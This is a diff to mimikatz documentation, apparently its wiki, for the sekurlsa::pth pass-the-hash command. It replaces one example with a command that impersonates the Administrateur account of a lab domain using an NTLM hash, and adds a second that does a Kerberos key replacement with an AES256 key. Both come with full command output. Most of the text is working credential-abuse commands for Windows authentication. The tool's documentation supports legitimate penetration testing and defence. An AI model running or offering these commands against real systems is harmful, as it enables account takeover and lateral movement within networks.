@@ -78,16 +78,24 @@ For this, it starts a process with a fake identity, then replaces fake informati
 * `/run` - _optional_ - the command line to run - default is: `cmd` to have a shell.
 
 ```
-mimikatz # sekurlsa::pth /user:utilisateur /domain:chocolate.local /ntlm:8e3a18d453ec2450c321003772d678d5 /run:"cmd /k dir \\win81.chocolate.local\test\flag.txt"
-user    : utilisateur
+mimikatz # sekurlsa::pth /user:Administrateur /domain:chocolate.local /ntlm:cc36cf7a8514893efccd332446158b1a
+user    : Administrateur
 domain  : chocolate.local
-NTLM    : 8e3a18d453ec2450c321003772d678d5
-Program : cmd /k dir \\win81.chocolate.local\test\flag.txt
-  |  PID  1944
-  |  TID  1952
-  |  LUID 0 ; 1279102 (00000000:0013847e)
-  \_ Data copy MSV1_0   @ 00000000002708A0 : OK !
-  \_ Data copy Kerberos @ 00000000002D1F78 (7 hash) : 18->23 17->23 23 -133 -128 24 -135 OK!
+program : cmd.exe
+NTLM    : cc36cf7a8514893efccd332446158b1a
+  |  PID  712
+  |  TID  300
+  |  LUID 0 ; 362544 (00000000:00058830)
+  \_ msv1_0   - data copy @ 000F8AF4 : OK !
+  \_ kerberos - data copy @ 000E23B8
+   \_ rc4_hmac_nt       OK
+   \_ rc4_hmac_old      OK
+   \_ rc4_md4           OK
+   \_ des_cbc_md5       -> null
+   \_ des_cbc_crc       -> null
+   \_ rc4_hmac_nt_exp   OK
+   \_ rc4_hmac_old_exp  OK
+   \_ *Password replace -> null
 ```
 **Remarks:**
 * this command does not work with minidumps (nonsense);
@@ -178,6 +186,27 @@ SID               : S-1-5-21-130452501-2365100805-3685010670-500
            rc4_md4           cc36cf7a8514893efccd332446158b1a
            rc4_hmac_nt_exp   cc36cf7a8514893efccd332446158b1a
            rc4_hmac_old_exp  cc36cf7a8514893efccd332446158b1a
+```
+Or for a strict Kerberos key replace :
+```
+mimikatz # sekurlsa::pth /user:Administrateur /domain:chocolate.local /aes256:b7268361386090314acce8d9367e55f55865e7ef8e670fbe4262d6c94098a9e9
+user    : Administrateur
+domain  : chocolate.local
+program : cmd.exe
+AES256  : b7268361386090314acce8d9367e55f55865e7ef8e670fbe4262d6c94098a9e9
+  |  PID  1732
+  |  TID  4004
+  |  LUID 0 ; 1550633 (00000000:0017a929)
+  \_ msv1_0   - data copy @ 00679D34 : OK !
+  \_ kerberos - data copy @ 00627730
+   \_ aes256_hmac       OK
+   \_ aes128_hmac       -> null
+   \_ rc4_hmac_nt       -> null
+   \_ rc4_hmac_old      -> null
+   \_ rc4_md4           -> null
+   \_ rc4_hmac_nt_exp   -> null
+   \_ rc4_hmac_old_exp  -> null
+   \_ *Password replace -> null
 ```
 
 ## dpapi
